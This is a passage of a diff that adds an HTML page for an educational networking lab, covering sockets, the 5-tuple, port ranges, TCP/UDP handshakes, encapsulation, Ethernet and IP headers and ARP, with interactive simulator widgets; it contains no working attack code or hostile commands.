@@ -1,0 +1,1336 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>ShadowXLab Cyber-OS — Ports, Protocols & Deep Packet Analysis Lab</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700;800&family=Inter:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+<style>
+:root {
+  --bg-deep: #060b11;
+  --bg-card: #0c1520;
+  --bg-sub: #101b29;
+  --bg-input: #080f18;
+  --border: #1e2f42;
+  --border-focus: #29d3ff;
+  --text: #e7f0f7;
+  --muted: #8ca2b6;
+  --accent: #ff3b30;
+  --accent-dim: rgba(255,59,48,0.12);
+  --accent-mid: rgba(255,59,48,0.35);
+  --cyan: #29d3ff;
+  --cyan-dim: rgba(41,211,255,0.12);
+  --green: #34d399;
+  --green-dim: rgba(52,211,153,0.12);
+  --amber: #f59e0b;
+  --amber-dim: rgba(245,158,11,0.12);
+  --purple: #a855f7;
+  --purple-dim: rgba(168,85,247,0.12);
+  --header-bg: #09121c;
+  --shadow: 0 10px 30px rgba(0,0,0,0.45);
+  --code-bg: #070d14;
+}
+[data-theme="light"] {
+  --bg-deep: #f5f7fa;
+  --bg-card: #ffffff;
+  --bg-sub: #f0f4f8;
+  --bg-input: #ffffff;
+  --border: #d2dbe5;
+  --border-focus: #0284c7;
+  --text: #0f172a;
+  --muted: #5e7188;
+  --accent: #dc2626;
+  --accent-dim: #fee2e2;
+  --accent-mid: #fca5a5;
+  --cyan: #0284c7;
+  --cyan-dim: #e0f2fe;
+  --green: #059669;
+  --green-dim: #d1fae5;
+  --amber: #d97706;
+  --amber-dim: #fef3c7;
+  --purple: #7c3aed;
+  --purple-dim: #ede9fe;
+  --header-bg: #ffffff;
+  --shadow: 0 8px 24px rgba(0,0,0,0.08);
+  --code-bg: #1e293b;
+}
+* { box-sizing: border-box; }
+body { margin: 0; background: var(--bg-deep); color: var(--text); font: 14px/1.55 Inter,system-ui,-apple-system,sans-serif; transition: background .15s, color .15s; }
+header { padding: 12px 24px; border-bottom: 1px solid var(--border); background: var(--header-bg); position: sticky; top: 0; z-index: 100; display: flex; align-items: center; justify-content: space-between; gap: 12px; box-shadow: var(--shadow); }
+.header-left { display: flex; align-items: center; gap: 12px; }
+.logo-badge { background: var(--accent); color: #fff; font-weight: 900; font-size: 13px; width: 30px; height: 30px; border-radius: 7px; display: grid; place-items: center; }
+.nav-btn { text-decoration: none; display: inline-flex; align-items: center; gap: 6px; font-size: 11px; padding: 6px 12px; border-radius: 6px; border: 1px solid var(--border); color: var(--text); background: var(--bg-card); font-weight: 700; transition: all .15s; }
+.nav-btn:hover { border-color: var(--accent); color: var(--accent); }
+.themetoggle { border: 1px solid var(--border); background: var(--bg-card); color: var(--text); width: 32px; height: 32px; border-radius: 50%; display: grid; place-items: center; font-size: 14px; cursor: pointer; padding: 0; }
+.themetoggle:hover { border-color: var(--accent); }
+.wrap { max-width: 1440px; margin: auto; padding: 24px 20px 80px; }
+.hero { background: linear-gradient(135deg, rgba(255,59,48,0.08), rgba(41,211,255,0.08)); border: 1px solid var(--border); border-radius: 14px; padding: 24px; margin-bottom: 24px; box-shadow: var(--shadow); position: relative; overflow: hidden; }
+.tag { color: var(--accent); font: bold 11px ui-monospace,monospace; letter-spacing: .15em; text-transform: uppercase; margin-bottom: 6px; display: inline-block; }
+.hero h1 { font-size: 32px; line-height: 1.2; margin: 4px 0 10px; font-weight: 900; letter-spacing: -.03em; }
+.hero p { color: var(--muted); font-size: 13px; margin: 0; max-width: 950px; line-height: 1.6; }
+.toc-bar { display: flex; gap: 6px; overflow-x: auto; padding: 10px 0 14px; margin-bottom: 20px; border-bottom: 1px solid var(--border); scrollbar-width: thin; }
+.toc-pill { padding: 6px 12px; border-radius: 99px; border: 1px solid var(--border); background: var(--bg-card); color: var(--muted); font-size: 11px; font-weight: 700; white-space: nowrap; text-decoration: none; transition: all .15s; }
+.toc-pill:hover, .toc-pill.active { border-color: var(--accent); color: var(--text); background: var(--accent-dim); }
+.phase-card { background: var(--bg-card); border: 1px solid var(--border); border-radius: 12px; margin-bottom: 22px; overflow: hidden; box-shadow: var(--shadow); }
+.phase-head { padding: 14px 18px; border-bottom: 1px solid var(--border); background: var(--bg-sub); display: flex; justify-content: space-between; align-items: center; flex-wrap: wrap; gap: 8px; }
+.phase-title { font-size: 14px; font-weight: 800; letter-spacing: .02em; display: flex; align-items: center; gap: 8px; }
+.phase-badge { font: bold 10px ui-monospace,monospace; padding: 3px 8px; border-radius: 4px; background: var(--accent-dim); color: var(--accent); border: 1px solid var(--accent-mid); }
+.phase-body { padding: 20px; }
+.grid-2 { display: grid; grid-template-columns: 1fr 1fr; gap: 16px; }
+.grid-3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 14px; }
+.grid-4 { display: grid; grid-template-columns: repeat(4, 1fr); gap: 10px; }
+@media(max-width:960px){.grid-2, .grid-3, .grid-4 { grid-template-columns: 1fr; }}
+.subcard { background: var(--bg-sub); border: 1px solid var(--border); border-radius: 9px; padding: 15px; }
+.subcard h4 { margin: 0 0 8px; font-size: 13px; font-weight: 800; display: flex; align-items: center; justify-content: space-between; }
+.metric-box { padding: 10px 12px; background: var(--bg-input); border: 1px solid var(--border); border-radius: 8px; font-family: 'JetBrains Mono',ui-monospace,monospace; }
+.metric-box small { display: block; color: var(--muted); font-size: 9px; margin-bottom: 2px; text-transform: uppercase; }
+.metric-box b { font-size: 13px; color: var(--text); }
+button, input, select, textarea { font: inherit; color: inherit; }
+button { cursor: pointer; border-radius: 6px; border: 1px solid var(--border); background: var(--bg-card); padding: 7px 14px; font-weight: 700; font-size: 12px; transition: all .15s; }
+button:hover { border-color: var(--cyan); }
+button.btn-primary { background: var(--accent); border-color: var(--accent); color: #fff; }
+button.btn-primary:hover { opacity: .9; }
+button.btn-cyan { background: var(--cyan); border-color: var(--cyan); color: #071018; }
+button:disabled { opacity: .45; cursor: not-allowed; }
+.terminal { background: var(--code-bg); border: 1px solid #233446; border-radius: 8px; overflow: hidden; font-family: 'JetBrains Mono',ui-monospace,monospace; font-size: 11.5px; }
+.term-bar { background: #121e2c; padding: 6px 12px; font-size: 10px; color: #8fa6ba; display: flex; justify-content: space-between; border-bottom: 1px solid #233446; }
+.term-body { padding: 12px; color: #7ce2b0; line-height: 1.6; max-height: 280px; overflow-y: auto; white-space: pre-wrap; }
+.wireshark-pane { border: 1px solid var(--border); border-radius: 8px; overflow: hidden; background: var(--bg-input); font-family: 'JetBrains Mono',ui-monospace,monospace; font-size: 11px; }
+.ws-bar { background: var(--bg-sub); padding: 7px 12px; border-bottom: 1px solid var(--border); display: flex; gap: 8px; align-items: center; }
+.ws-filter-input { flex: 1; background: var(--bg-input); border: 1px solid var(--border); border-radius: 4px; padding: 4px 8px; color: var(--text); font: inherit; }
+.ws-table-wrap { max-height: 240px; overflow-y: auto; }
+table.ws-table { width: 100%; border-collapse: collapse; font-size: 11px; }
+table.ws-table th { background: var(--bg-sub); color: var(--muted); padding: 6px 8px; text-align: left; border-bottom: 1px solid var(--border); position: sticky; top: 0; }
+table.ws-table td { padding: 6px 8px; border-bottom: 1px solid var(--border); white-space: nowrap; }
+table.ws-table tbody tr { cursor: pointer; }
+table.ws-table tbody tr:hover { background: rgba(41,211,255,0.08); }
+table.ws-table tbody tr.active { background: rgba(41,211,255,0.18); font-weight: bold; }
+.packet-tree { padding: 10px; background: var(--bg-card); border-top: 1px solid var(--border); }
+.tree-node { padding: 3px 6px; cursor: pointer; border-radius: 4px; user-select: none; margin: 1px 0; }
+.tree-node:hover { background: var(--bg-sub); }
+.tree-node.expanded > .tree-arrow::before { content: '▾ '; }
+.tree-node > .tree-arrow::before { content: '▸ '; }
+.tree-leaf { padding-left: 20px; color: var(--muted); font-size: 10.5px; }
+.tree-leaf.highlight { color: var(--cyan); font-weight: bold; background: var(--cyan-dim); border-radius: 3px; }
+.sla-timer { display: inline-flex; align-items: center; gap: 6px; padding: 4px 10px; border-radius: 99px; background: rgba(255,59,48,0.15); border: 1px solid var(--accent); color: var(--accent); font: bold 12px 'JetBrains Mono',monospace; }
+.interactive-packet { position: relative; height: 160px; background: var(--bg-sub); border: 1px solid var(--border); border-radius: 8px; overflow: hidden; display: flex; align-items: center; justify-content: space-between; padding: 0 40px; margin: 12px 0; }
+.node-box { text-align: center; z-index: 2; }
+.node-icon { font-size: 28px; background: var(--bg-card); border: 1px solid var(--border); border-radius: 10px; padding: 10px; display: inline-block; }
+.wire-track { position: absolute; left: 80px; right: 80px; height: 4px; background: var(--border); z-index: 1; border-radius: 2px; }
+.flying-packet { position: absolute; top: 50%; transform: translateY(-50%); padding: 5px 12px; border-radius: 6px; font: bold 10px 'JetBrains Mono',monospace; z-index: 5; display: none; }
+.role-tabs { display: flex; gap: 4px; border-bottom: 1px solid var(--border); margin-bottom: 14px; overflow-x: auto; }
+.role-tab { padding: 8px 14px; border: 0; background: transparent; color: var(--muted); font-weight: 700; border-bottom: 2px solid transparent; border-radius: 0; }
+.role-tab.active { color: var(--accent); border-bottom-color: var(--accent); }
+.role-panel { display: none; }
+.role-panel.active { display: block; }
+.quiz-opt { padding: 9px 12px; border: 1px solid var(--border); border-radius: 6px; margin: 6px 0; cursor: pointer; background: var(--bg-input); transition: all .15s; font-size: 12px; }
+.quiz-opt:hover { border-color: var(--cyan); background: var(--bg-sub); }
+.quiz-opt.correct { border-color: var(--green) !important; color: var(--green) !important; background: var(--green-dim) !important; font-weight: bold; }
+.quiz-opt.incorrect { border-color: var(--accent) !important; color: var(--accent) !important; background: var(--accent-dim) !important; font-weight: bold; }
+.badge-role { font-size: 9.5px; padding: 2px 7px; border-radius: 99px; text-transform: uppercase; font-weight: 800; border: 1px solid; }
+.badge-soc { background: var(--accent-dim); color: var(--accent); border-color: var(--accent-mid); }
+.badge-vapt { background: var(--amber-dim); color: var(--amber); border-color: rgba(245,158,11,0.3); }
+.badge-firewall { background: var(--cyan-dim); color: var(--cyan); border-color: rgba(41,211,255,0.3); }
+.badge-threat { background: var(--purple-dim); color: var(--purple); border-color: rgba(168,85,247,0.3); }
+.badge-grc { background: var(--green-dim); color: var(--green); border-color: rgba(52,211,153,0.3); }
+</style>
+<script>(function(){try{var t=localStorage.getItem('shadowxlab-theme')||'dark';document.documentElement.setAttribute('data-theme',t);}catch(e){}})();</script>
+</head>
+<body>
+
+<header>
+  <div class="header-left">
+    <div class="logo-badge">SX</div>
+    <a href="index.html" class="nav-btn">
+      <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="m3 9 9-7 9 7v11a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2z"/></svg> 🏠 Platform Home
+    </a>
+    <a href="networking-lab.html" class="nav-btn">
+      <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="m15 18-6-6 6-6"/></svg> 🧮 IP Addressing Lab
+    </a>
+    <b>SHADOW<i>XLAB</i> <span class="muted" style="font-size:11px;font-weight:normal;">· CYBER-OS PORTS, PROTOCOLS &amp; WIRESHARK DEEP PACKET SUITE</span></b>
+  </div>
+  <div style="display:flex;align-items:center;gap:10px;">
+    <span class="sla-timer" id="globalSlaTimer">⚡ SIM ENGINE ACTIVE</span>
+    <button class="themetoggle" id="themeToggle" onclick="toggleTheme()" aria-label="Toggle dark mode" title="Toggle dark mode">🌙</button>
+  </div>
+</header>
+
+<main class="wrap">
+
+<div class="hero">
+  <span class="tag">SHADOWXLAB CYBER-OS · 30-PHASE INTERACTIVE LAB</span>
+  <h1>Ports, Protocols &amp; Deep Packet Inspection Engine</h1>
+  <p>From the application socket and 5-tuple down to Layer 2 Ethernet frames, transport state machines, Wireshark conversation forensics, and role-aligned operations across SOC, VAPT, Threat Hunting, Firewall Engineering, and Compliance.</p>
+</div>
+
+<nav class="toc-bar" id="tocBar">
+  <a href="#p01" class="toc-pill active">01 Socket Intro</a>
+  <a href="#p02" class="toc-pill">02 5-Tuple</a>
+  <a href="#p03" class="toc-pill">03 Port ≠ Protocol</a>
+  <a href="#p04" class="toc-pill">04 TCP vs UDP</a>
+  <a href="#p05" class="toc-pill">05 Encapsulation</a>
+  <a href="#p06" class="toc-pill">06 Ethernet Frame</a>
+  <a href="#p07" class="toc-pill">07 IP &amp; IPv6</a>
+  <a href="#p08" class="toc-pill">08 ARP &amp; ND</a>
+  <a href="#p09" class="toc-pill">09 DNS Dissection</a>
+  <a href="#p10" class="toc-pill">10 HTTP Analysis</a>
+  <a href="#p11" class="toc-pill">11 TLS / HTTPS</a>
+  <a href="#p12" class="toc-pill">12 DHCP Sequence</a>
+  <a href="#p13" class="toc-pill">13 ICMP Diagnostics</a>
+  <a href="#p14" class="toc-pill">14 SMB Lateral Movement</a>
+  <a href="#p15" class="toc-pill">15 Conversations</a>
+  <a href="#p16" class="toc-pill">16 Wireshark UI</a>
+  <a href="#p17" class="toc-pill">17 Capture vs Display</a>
+  <a href="#p18" class="toc-pill">18 Protocol Analyzer</a>
+  <a href="#p19" class="toc-pill">19 Follow TCP Stream</a>
+  <a href="#p20" class="toc-pill">20 TCP Troubleshooting</a>
+  <a href="#p21" class="toc-pill">21 Statistics Engine</a>
+  <a href="#p22" class="toc-pill">22 Expert Info</a>
+  <a href="#p23" class="toc-pill">23 Protocol Abuse</a>
+  <a href="#p24" class="toc-pill">24 SOC Analyst</a>
+  <a href="#p25" class="toc-pill">25 VAPT</a>
+  <a href="#p26" class="toc-pill">26 Firewall</a>
+  <a href="#p27" class="toc-pill">27 Threat Hunter</a>
+  <a href="#p28" class="toc-pill">28 GRC &amp; Audit</a>
+  <a href="#p29" class="toc-pill">29 Cyber Pressure SLA</a>
+  <a href="#p30" class="toc-pill">30 Capstone Incident</a>
+</nav>
+
+<!-- PHASE 01 -->
+<section class="phase-card" id="p01">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 01</span> Network Communication: Start With the Socket</div>
+    <span class="badge-role badge-soc">Foundational Concept</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted"><strong>What actually happens when an application communicates?</strong> An application does not speak raw electrical pulses or direct fibers. It opens a <em>socket</em>—the communication doorway managed by the operating system kernel.</p>
+    <div class="grid-2" style="margin-top:14px;">
+      <div class="subcard">
+        <h4>1. Communication Stack</h4>
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;background:var(--bg-input);padding:14px;border-radius:8px;border:1px solid var(--border);line-height:1.7;">
+          <span style="color:#f59e0b">Application</span> (e.g. Chrome browser, curl)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;│<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
+          <span style="color:#29d3ff">Socket</span> (Local OS communication descriptor)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;├── <span style="color:var(--text)">IP Address</span> (Where does it go? Host identity)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;├── <span style="color:var(--accent)">Port</span> (Which process endpoint on the host?)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;└── <span style="color:#34d399">Protocol</span> (How will data be transmitted? TCP/UDP)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;│<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
+          <span style="color:#a855f7">Kernel Network Stack</span> (Buffer, Flags, Route table)<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;│<br>
+          &nbsp;&nbsp;&nbsp;&nbsp;▼<br>
+          <span style="color:#29d3ff">Network Interface Controller (NIC) → Wire / Radio</span>
+        </div>
+      </div>
+      <div class="subcard">
+        <h4>2. Interactive Socket Creation Simulator</h4>
+        <p class="muted" style="font-size:12px;">Trigger an application request to inspect the live socket creation in kernel space:</p>
+        <div style="display:flex;gap:8px;margin-bottom:12px;">
+          <select id="p01AppSelect" style="background:var(--bg-input);border:1px solid var(--border);border-radius:6px;padding:6px 10px;font-size:12px;">
+            <option value="https">Browser → https://example.com</option>
+            <option value="ssh">Admin Terminal → ssh bastion.internal</option>
+            <option value="dns">Resolver → DNS lookup query</option>
+          </select>
+          <button class="btn-primary" onclick="P01.createSocket()">Open Socket</button>
+        </div>
+        <div id="p01SocketOutput" class="metric-box" style="font-size:11px;min-height:90px;">
+          Click "Open Socket" to inspect how the OS instantiates the socket descriptor.
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 02 -->
+<section class="phase-card" id="p02">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 02</span> Socket Anatomy &amp; The 5-Tuple Inspector</div>
+    <span class="badge-role badge-firewall">Network / SIEM Core</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">Every IP session across the internet is uniquely identified by the <strong>5-Tuple</strong>. Firewalls, NetFlow, SIEMs, Wireshark, and IDSs rely on this exact construct to track conversations.</p>
+    <div class="grid-2" style="margin-top:14px;">
+      <div class="subcard">
+        <h4>Interactive 5-Tuple Inspector</h4>
+        <div class="grid-2" style="gap:8px;margin-bottom:10px;">
+          <div class="metric-box"><small>1. SOURCE IP</small><input id="p02SrcIp" value="10.10.20.15" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;" oninput="P02.update()"></div>
+          <div class="metric-box"><small>2. SOURCE PORT (EPHEMERAL)</small><input id="p02SrcPort" value="51542" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;" oninput="P02.update()"></div>
+          <div class="metric-box"><small>3. DESTINATION IP</small><input id="p02DstIp" value="142.250.72.14" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;" oninput="P02.update()"></div>
+          <div class="metric-box"><small>4. DESTINATION PORT</small><input id="p02DstPort" value="443" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;" oninput="P02.update()"></div>
+        </div>
+        <div class="metric-box" style="margin-bottom:10px;"><small>5. TRANSPORT PROTOCOL</small>
+          <select id="p02Proto" style="width:100%;background:transparent;border:0;font:inherit;color:inherit;" onchange="P02.update()">
+            <option value="TCP">TCP (Transmission Control Protocol - 6)</option>
+            <option value="UDP">UDP (User Datagram Protocol - 17)</option>
+          </select>
+        </div>
+        <div id="p02TupleSummary" style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--cyan);background:var(--bg-input);padding:10px;border-radius:6px;border:1px solid var(--border);">
+          5-Tuple: 10.10.20.15:51542 ──[TCP]──► 142.250.72.14:443
+        </div>
+      </div>
+      <div class="subcard">
+        <h4>Socket Direction &amp; State</h4>
+        <div class="grid-3" style="margin-bottom:10px;">
+          <div class="metric-box"><small>DIRECTION</small><b id="p02Dir">OUTBOUND</b></div>
+          <div class="metric-box"><small>STATE</small><b id="p02State" style="color:var(--green)">ESTABLISHED</b></div>
+          <div class="metric-box"><small>PROCESS</small><b>chrome.exe (PID 4812)</b></div>
+        </div>
+        <p class="muted" style="font-size:11.5px;">When the server replies, the <strong>Source and Destination reverse</strong>: Server 142.250.72.14:443 becomes Source, and Client 10.10.20.15:51542 becomes Destination. The OS matches the incoming segment against its active socket table.</p>
+        <button onclick="P02.reverseFlow()">⇄ Simulate Return Packet Flow</button>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 03 -->
+<section class="phase-card" id="p03">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 03</span> Critical Distinction: Ports Are NOT Protocols</div>
+    <span class="badge-role badge-vapt">Security Assessment</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">A junior tester assumes port 443 is always HTTPS and port 53 is always DNS. <strong>A senior analyst knows a port is merely a numeric index. Any protocol can run on any port, and any application can bind to any unreserved port.</strong></p>
+    <div class="grid-3" style="margin-top:14px;">
+      <div class="subcard">
+        <h4>Port Categories</h4>
+        <ul style="font-size:11.5px;color:var(--muted);padding-left:16px;margin:0;">
+          <li><strong style="color:var(--accent)">0 – 1023:</strong> Well-Known / System Ports (Root/Admin privilege required on Unix)</li>
+          <li><strong style="color:var(--cyan)">1024 – 49151:</strong> Registered User Ports (IANA designated services)</li>
+          <li><strong style="color:var(--green)">49152 – 65535:</strong> Dynamic / Ephemeral Ports (Client-side temporary allocation)</li>
+        </ul>
+      </div>
+      <div class="subcard">
+        <h4>Multi-Use Port Demystifier</h4>
+        <div style="font-size:11.5px;color:var(--muted);">
+          <strong>Port 443 can carry:</strong>
+          <div style="font-family:'JetBrains Mono',monospace;font-size:10px;margin-top:4px;color:var(--text);">
+            • HTTPS (HTTP/1.1 over TLS)<br>
+            • HTTP/2 over TLS<br>
+            • HTTP/3 (QUIC / UDP 443)<br>
+            • OpenVPN / Shadowsocks / Tor bridges (evading port firewalls)
+          </div>
+        </div>
+      </div>
+      <div class="subcard">
+        <h4>Interactive Port Lookup &amp; Deception</h4>
+        <input id="p03PortSearch" placeholder="Type port (e.g. 445, 53, 4444)..." style="width:100%;background:var(--bg-input);border:1px solid var(--border);border-radius:6px;padding:6px;font-size:12px;" oninput="P03.searchPort()">
+        <div id="p03PortResult" style="font-size:11px;margin-top:8px;color:var(--text);"></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 04 -->
+<section class="phase-card" id="p04">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 04</span> Transport Layer: TCP vs UDP State Machines</div>
+    <span class="badge-role badge-soc">Core Protocol Engineering</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">TCP provides reliability, connection state, sequencing, flow control, and retransmissions. UDP provides raw, stateless, low-latency datagram transmission with zero overhead.</p>
+    <div class="grid-2" style="margin-top:14px;">
+      <div class="subcard">
+        <h4>1. TCP 3-Way Handshake &amp; State Simulation</h4>
+        <div class="interactive-packet">
+          <div class="node-box"><div class="node-icon">💻</div><br><b>CLIENT</b><br><small class="muted">10.10.20.15</small></div>
+          <div class="wire-track"></div>
+          <div class="node-box"><div class="node-icon">🖥️</div><br><b>SERVER</b><br><small class="muted">10.10.20.10</small></div>
+          <div id="p04Packet" class="flying-packet" style="background:#ff3b30;color:#fff;">SYN [Seq=0]</div>
+        </div>
+        <div style="display:flex;gap:8px;flex-wrap:wrap;">
+          <button class="btn-primary" onclick="P04.stepHandshake()">Step 1: Send SYN ▶</button>
+          <button onclick="P04.sendRst()">Send RST (Abort)</button>
+          <button onclick="P04.resetHandshake()">↺ Reset</button>
+        </div>
+        <div id="p04HandshakeLog" class="terminal" style="margin-top:10px;min-height:90px;">
+          <div class="term-bar"><span>TCP CONNECTION TRACKER</span><span id="p04StateLabel">CLOSED</span></div>
+          <div class="term-body" id="p04LogBody">Ready to initiate TCP 3-Way Handshake.</div>
+        </div>
+      </div>
+      <div class="subcard">
+        <h4>2. TCP Header Flags &amp; Flow Control Matrix</h4>
+        <div class="grid-3" style="gap:6px;font-size:11px;">
+          <div class="metric-box"><small>SYN</small><b>Synchronize sequence numbers</b></div>
+          <div class="metric-box"><small>ACK</small><b>Acknowledgment field valid</b></div>
+          <div class="metric-box"><small>FIN</small><b>Graceful connection teardown</b></div>
+          <div class="metric-box"><small>RST</small><b>Hard reset / port closed</b></div>
+          <div class="metric-box"><small>PSH</small><b>Push data directly to app</b></div>
+          <div class="metric-box"><small>URG</small><b>Urgent pointer valid</b></div>
+        </div>
+        <div style="margin-top:10px;font-size:11.5px;color:var(--muted);">
+          <strong>Flow Control:</strong> <span style="color:var(--cyan)">Window Size</span> advertises available buffer space; <span style="color:var(--accent)">Zero Window</span> indicates receiver exhaustion; <span style="color:#f59e0b">SACK</span> allows selective retransmission of dropped segments without resending all subsequent bytes.
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 05 -->
+<section class="phase-card" id="p05">
+  <div class="phase-head">
+    <div class="phase-title"><span class="phase-badge">PHASE 05</span> From Socket to Packet: Encapsulation &amp; Decapsulation</div>
+    <span class="badge-role badge-soc">Architecture</span>
+  </div>
+  <div class="phase-body">
+    <p class="muted">When data leaves an application, each layer prepends its control header (Encapsulation). When the NIC receives raw bits, it strips headers layer-by-layer up to the application (Decapsulation).</p>
+    <div class="subcard" style="margin-top:12px;">
+      <h4>Interactive Encapsulation Pipeline</h4>
+      <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;font-family:'JetBrains Mono',monospace;font-size:11px;margin-bottom:12px;">
+        <span style="padding:6px 10px;background:rgba(168,85,247,0.15);color:#a855f7;border:1px solid rgba(168,85,247,0.4);border-radius:6px;">L7: HTTP Payload ("GET /")</span>
+        <span>+</span>
+        <span style="padding:6px 10px;background:rgba(255,59,48,0.15);color:#ff6b61;border:1px solid rgba(255,59,48,0.4);border-radius:6px;">L4: TCP Header (Ports + Seq)</span>
+        <span>+</span>
+        <span style="padding:6px 10px;background:rgba(41,211,255,0.15);color:#29d3ff;border:1px solid rgba(41,211,255,0.4);border-radius:6px;">L3: IP Header (Src/Dst IPs + TTL)</span>
+        <span>+</span>
+        <span style="padding:6px 10px;background:rgba(52,211,153,0.15);color:#34d399;border:1px solid rgba(52,211,153,0.4);border-radius:6px;">L2: Ethernet Frame (MACs + EtherType + FCS)</span>
+        <span>=</span>
+        <span style="padding:6px 10px;background:var(--bg-input);color:var(--text);border:1px solid var(--border);border-radius:6px;font-weight:bold;">WIRE BITS (1010110...)</span>
+      </div>
+      <button class="btn-cyan" onclick="P05.runPipeline()">▶ Visualize Layer-by-Layer Transmission</button>
+      <div id="p05PipelineLog" class="terminal" style="margin-top:10px;min-height:80px;">
+        <div class="term-body" id="p05PipelineBody">Click Visualize to step through the header encapsulation and decapsulation pipeline.</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- PHASE 06 & 07: ETHERNET & IP HEADERS -->
+<div class="grid-2">
+  <section class="phase-card" id="p06">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 06</span> Layer 2: Ethernet Frame Analysis</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">Ethernet II frames encapsulate network packets across physical LAN segments. Inspect the exact byte structure:</p>
+      <div style="font-family:'JetBrains Mono',monospace;font-size:10px;border:1px solid var(--border);border-radius:6px;overflow:hidden;margin-bottom:10px;">
+        <div style="background:var(--bg-sub);padding:6px;border-bottom:1px solid var(--border);display:grid;grid-template-columns:repeat(4,1fr);text-align:center;">
+          <span style="color:#34d399">Dest MAC (6B)</span>
+          <span style="color:#29d3ff">Src MAC (6B)</span>
+          <span style="color:#f59e0b">EtherType (2B)</span>
+          <span style="color:#a855f7">FCS / CRC (4B)</span>
+        </div>
+        <div style="padding:8px;background:var(--bg-input);line-height:1.6;">
+          • Dest MAC: 00:0c:29:84:11:ae (Unicast / Gateway)<br>
+          • Src MAC: 00:50:56:c0:00:08 (VMware OUI)<br>
+          • EtherType: 0x0800 (IPv4) | 0x86DD (IPv6) | 0x0806 (ARP)<br>
+          • VLAN 802.1Q: Tag 0x8100 (Priority + VLAN ID)
+        </div>
+      </div>
+      <button onclick="P06.inspectFrame()">Inspect Sample Frame</button>
+      <div id="p06FrameOut" style="margin-top:6px;font-size:11px;color:var(--muted);"></div>
+    </div>
+  </section>
+
+  <section class="phase-card" id="p07">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 07</span> Layer 3: IPv4 &amp; IPv6 Header Dissection</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">IPv4 headers contain 14 distinct fields; IPv6 streamlines this with a fixed 40-byte base header:</p>
+      <div style="font-family:'JetBrains Mono',monospace;font-size:10px;border:1px solid var(--border);border-radius:6px;padding:8px;background:var(--bg-input);margin-bottom:10px;line-height:1.6;">
+        <span style="color:#29d3ff">IPv4 Header:</span> Version=4 | IHL=5 (20B) | DSCP=0 | Total Len=60B<br>
+        Ident=0x41f2 | Flags=0x02 (DF - Don't Fragment) | TTL=64<br>
+        Protocol=6 (TCP) | Header Checksum=0x83e1 | Src=10.10.20.15 | Dst=10.10.20.10<br><br>
+        <span style="color:#34d399">IPv6 Header:</span> Version=6 | Traffic Class=0 | Flow Label=0x12a9<br>
+        Payload Len=20B | Next Header=6 (TCP) | Hop Limit=64
+      </div>
+      <button onclick="P07.toggleFrag()">Simulate Fragmentation (DF Flag cleared)</button>
+      <div id="p07FragOut" style="margin-top:6px;font-size:11px;color:var(--muted);"></div>
+    </div>
+  </section>
+</div>
+
+<!-- PHASE 08 & 09: ARP & DNS -->
+<div class="grid-2">
+  <section class="phase-card" id="p08">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 08</span> ARP &amp; Neighbor Discovery (L2/L3 Binding)</div>
+    </div>
+    <div class="phase-body">
+      <p class="muted" style="font-size:12px;">How does an IP find its MAC address on the local wire? <strong>ARP Request ("Who has 10.10.20.1?")</strong> broadcasts to FF:FF:FF:FF:FF:FF; <strong>ARP Reply</strong> answers unicast.</p>
+      <div class="terminal" style="margin-bottom:10px;">
+        <div class="term-bar"><span>ARP TABLE (10.10.20.15)</span><span>CACHE</span></div>
+        <div class="term-body" id="p08ArpTable">
+Internet Address    Physical Address      Type
+10.10.20.1          00:50:56:ea:32:01     dynamic
+10.10.20.10         00:50:56:c0:00:08     dynamic
+        </div>
+      </div>
+      <div style="display:flex;gap:6px;">
+        <button onclick="P08.sendArpRequest()">Send ARP Request</button>
+        <button class="btn-primary" onclick="P08.simulateSpoof()">Simulate ARP Spoof Attack</button>
+      </div>
+      <div id="p08ArpAlert" style="margin-top:8px;font-size:11px;"></div>
+    </div>
+  </section>
+
+  <section class="phase-card" id="p09">
+    <div class="phase-head">
+      <div class="phase-title"><span class="phase-badge">PHASE 09</span> DNS Protocol Deep-Dive &amp; Security</div>
+    </div>
